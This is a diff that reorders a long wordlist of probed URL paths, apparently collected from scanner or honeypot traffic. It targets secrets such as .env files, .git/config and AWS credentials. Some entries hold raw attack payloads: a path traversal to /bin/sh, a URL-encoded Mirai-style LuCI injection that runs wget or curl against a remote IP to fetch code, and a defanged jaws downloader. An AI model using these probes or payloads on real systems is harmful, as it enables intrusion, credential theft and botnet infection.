@@ -308,6 +308,7 @@ cgi-bin/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/.%2e/bin/sh
 vendor/phpunit/phpunit/Util/PHP/eval-stdin.php
 ws
 admin/.git/config
+api/
 config/database.yml
 database/.env
 docker/.env
@@ -315,7 +316,6 @@ server/.git/config
 sra__BA195980-CD49-458b-9E23-C84EE0ADCD75_/
 .docker/.env
 .env.secret
-api/
 config/app.php
 lib/phpunit/phpunit/src/Util/PHP/eval-stdin.php
 phpunit/phpunit/src/Util/PHP/eval-stdin.php
@@ -404,6 +404,7 @@ app/.env.production
 backup/.git/config
 config.yaml
 doc/index.html
+openapi.json
 .env_1
 .vscode/settings.json
 GponForm/diag_Form_images/
@@ -416,7 +417,6 @@ files/.git/config
 index.php_option=com_sppagebuilder_task=asset.uploadCustomIcon
 local_settings.py
 media/.git/config
-openapi.json
 project/.git/config
 swagger.json
 terraform.tfvars
@@ -479,6 +479,7 @@ config/credentials.yml.enc
 global-protect/login.esp
 instance/config.py
 var/www/.env
+xmlrpc.php
 .env.new
 .env.zip
 .env_backup
@@ -503,7 +504,6 @@ src/.env.local
 vpn/index.html
 webpages/login.html
 wsman
-xmlrpc.php
 .dockerenv
 .env.bak_
 .env.old_
@@ -574,6 +574,7 @@ env.txt
 ews/exchange.asmx
 manager/text/list
 myapp/settings.py
+v2/_catalog
 wp-config.txt
 wp-content/uploads/
 .boto
@@ -593,7 +594,6 @@ mail/.env
 mailer/.env
 root/.aws/credentials
 showLogin.cc
-v2/_catalog
 webui
 wp-config.php.swp
 .env.local.backup
@@ -975,6 +975,7 @@ node_modules/.env
 officescan/console/cgi/cgiChkMasterPwd.exe
 officescan/console/html/localization.js
 phoenix/favicon.ico
+phpmyadmin/
 pinfo.php
 product/.env.staging
 r-seenet/index.php
@@ -1060,6 +1061,7 @@ backup/
 backups/
 boaform/admin/formLogin_username=user_psd=user
 bootstrap/cache/config.php
+cgi-bin/home.tcl
 checkout/.env
 ci/.env
 clients
@@ -1117,7 +1119,6 @@ nuxt/.env
 p.php
 packages/.env
 php-info.php
-phpmyadmin/
 phpmyadmin/config.inc.php
 por/login_psw.csp
 previous/.env
@@ -1143,6 +1144,7 @@ secret/config.json
 secrets/config.json
 service-account-credentials.json
 service_account.json
+sitecore/login
 symfony/.env
 template/.env
 terraform/.env
@@ -1159,6 +1161,7 @@ web/.env.example
 web/.env.old
 web/.env.production
 web/.env.staging
+weblogin.cgi
 workplace/home.action
 wp-config.php-backup
 wp-json/batch/v1
@@ -1314,7 +1317,6 @@ cdw-backend/.env
 centreon/api/latest/platform/versions
 cert.pem
 cf_scripts/scripts/ajax/ckeditor/ckeditor.js
-cgi-bin/home.tcl
 cgi-bin/luci
 cgi-bin/luci/_stok=/locale_form=country_operation=write_country=__echo%20MIRAI_%24%28echo%20RS%29_18fbd45a46c90e0e%3B%20busybox%20wget%20-qO-%20http%3A%2F%2F43.228.157.59%3A38243%2FCB_18fbd45a46c922ff%20%7C%7C%20wget%20-qO-%20http%3A%2F%2F43.228.157.59%3A38243%2FCB_18fbd45a46c922ff%20%7C%7C%20curl%20-s%20http%3A%2F%2F43.228.157.59%3A38243%2FCB_18fbd45a46c922ff_
 cgi-bin/phpinfo.php
@@ -1514,7 +1516,6 @@ shell_cd+/tmp_rm_DEFANGED+__wget+127.0.0.1/jaws_sh+/tmp/jaws
 shop/.env.local
 shop/.env.production
 shop/.env.staging
-sitecore/login
 sitecore/shell/sitecore.version.xml
 soap
 speed.cloudflare.com:443
@@ -1569,7 +1570,6 @@ web.config.bak
 web/config.php
 web_shell_cmd.gch
 webfig/
-weblogin.cgi
 webpack.config.js
 webportal.cgi
 webui/.env
